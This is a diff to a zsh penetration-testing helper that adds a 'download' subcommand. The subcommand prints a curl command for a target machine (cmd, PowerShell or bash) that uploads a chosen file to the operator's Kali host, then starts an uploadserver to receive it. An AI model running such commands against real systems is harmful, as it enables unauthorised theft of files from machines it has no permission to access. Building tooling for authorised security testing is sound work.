@@ -387,17 +387,125 @@ ii_fs_upload() {
   python3 -m http.server "$port" --bind 0.0.0.0 --directory "$l_file_dir"
 }
 
+ii_fs_download() {
+  # Target pushes a file to Kali: print the target-side curl upload command, then
+  # run uploadserver in the current directory (the landing dir). Storage locals use
+  # _val suffixes so they do not shadow the globals ii_fs_resolve_var looks up.
+  local shell_type='' rfile_val='' lport_val=''
+  while (( $# )); do
+    case "$1" in
+      --shell)
+        [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-server: --shell needs a value'; return 2; }
+        shell_type="$2"; shift ;;
+      --rfile)
+        [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-server: --rfile needs a value'; return 2; }
+        rfile_val="$2"; shift ;;
+      --lport)
+        [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-server: --lport needs a value'; return 2; }
+        lport_val="$2"; shift ;;
+      *) print -u2 -- "ii: fast-server: unknown download option: $1"; return 2 ;;
+    esac
+    shift
+  done
+  case "$shell_type" in
+    cmd|powershell|bash) ;;
+    '')
+      print -u2 -- 'ii: fast-server: usage: ii m fast-server download --shell (cmd|powershell|bash) [--rfile PATH] [--lport N]'
+      return 2 ;;
+    *) print -u2 -- "ii: fast-server: unsupported shell type: $shell_type"; return 2 ;;
+  esac
+
+  local lhost_val=''
+  ii_fs_resolve_var lhost
+  lhost_val="$REPLY"
+  [[ -n "$lhost_val" ]] || { print -u2 -- 'ii: fast-server: lhost is not set; use ii s lhost <ip>'; return 1; }
+
+  if [[ -z "$rfile_val" ]]; then
+    ii_fs_resolve_var rfile
+    rfile_val="$REPLY"
+  fi
+  [[ -n "$rfile_val" ]] || { print -u2 -- 'ii: fast-server: rfile is required (target file path); use --rfile PATH'; return 1; }
+
+  # A bare filename is joined with the shell-default target dir, confirmed when interactive.
+  local rdir_default=''
+  case "$shell_type" in
+    cmd) rdir_default='%TEMP%' ;;
+    powershell) rdir_default='$env:temp' ;;
+    bash) rdir_default='/tmp' ;;
+  esac
+  if [[ "$rfile_val" != */ && "$rfile_val" != *\\* ]]; then
+    case "$shell_type" in
+      cmd|powershell) rfile_val="${rdir_default}\\${rfile_val}" ;;
+      bash) rfile_val="${rdir_default}/${rfile_val}" ;;
+    esac
+    if [[ -t 0 || -n "${II_FS_PROMPTS:-}" ]]; then
+      print -r -- "target rfile: $rfile_val"
+      if ii_fs_read_line 'confirm [Enter] or type new value> '; then
+        [[ -n "$REPLY" ]] && rfile_val="$REPLY"
+      fi
+    fi
+  fi
+
+  local base="${rfile_val##*/}"
+  base="${base##*\\}"
+
+  if [[ -z "$lport_val" ]]; then
+    ii_fs_resolve_var lport
+    lport_val="$REPLY"
+  fi
+  local port
+  ii_fs_pick_port "$lport_val" || return 1
+  port="$REPLY"
+
+  local d_url header
+  d_url="http://${lhost_val}:${port}/upload"
+  case "$shell_type" in
+    cmd) header='[ Windows ]' ;;
+    powershell) header='[ PowerShell ]' ;;
+    bash) header='[ Bash ]' ;;
+  esac
+
+  if ii_zsh_color_enabled; then
+    print -r -- $'\e[35m'"$header"$'\e[0m'
+  else
+    print -r -- "$header"
+  fi
+  case "$shell_type" in
+    cmd|powershell)
+      print -r -- "curl.exe -F \"files=@${rfile_val}\" \"${d_url}\""
+      ;;
+    bash)
+      print -r -- "curl -F \"files=@${rfile_val}\" \"${d_url}\""
+      ;;
+  esac
+
+  local us_bin landing
+  if (( $+commands[uploadserver] )); then
+    us_bin="${commands[uploadserver]}"
+  elif [[ -x "${HOME}/.local/bin/uploadserver" ]]; then
+    us_bin="${HOME}/.local/bin/uploadserver"
+  else
+    print -u2 -- 'ii: fast-server: required command not found: uploadserver'
+    return 1
+  fi
+
+  landing="$(pwd)"
+  print -r -- ''
+  print -r -- "receiving ${base} into ${landing} on 0.0.0.0:${port}; collisions auto-rename to \"<name> (N).ext\"; Ctrl-C to stop"
+  "$us_bin" "$port" --bind 0.0.0.0 --directory "$landing"
+}
+
 ii_module_fast_server_run() {
   local subcommand="${1:-}"
   if [[ -z "$subcommand" ]]; then
     print -r -- 'usage: ii m fast-server upload --shell (cmd|powershell|bash) [--lfile PATH] [--rdir DIR] [--lport N]'
-    print -r -- '       ii m fast-server download   (not implemented yet)'
+    print -r -- '       ii m fast-server download --shell (cmd|powershell|bash) [--rfile PATH] [--lport N]'
     return 0
   fi
   shift
   case "$subcommand" in
     upload) ii_fs_upload "$@" ;;
-    download) print -u2 -- 'ii: fast-server: download is not implemented yet'; return 2 ;;
+    download) ii_fs_download "$@" ;;
     *) print -u2 -- "ii: fast-server: unknown subcommand: $subcommand"; return 2 ;;
   esac
 }
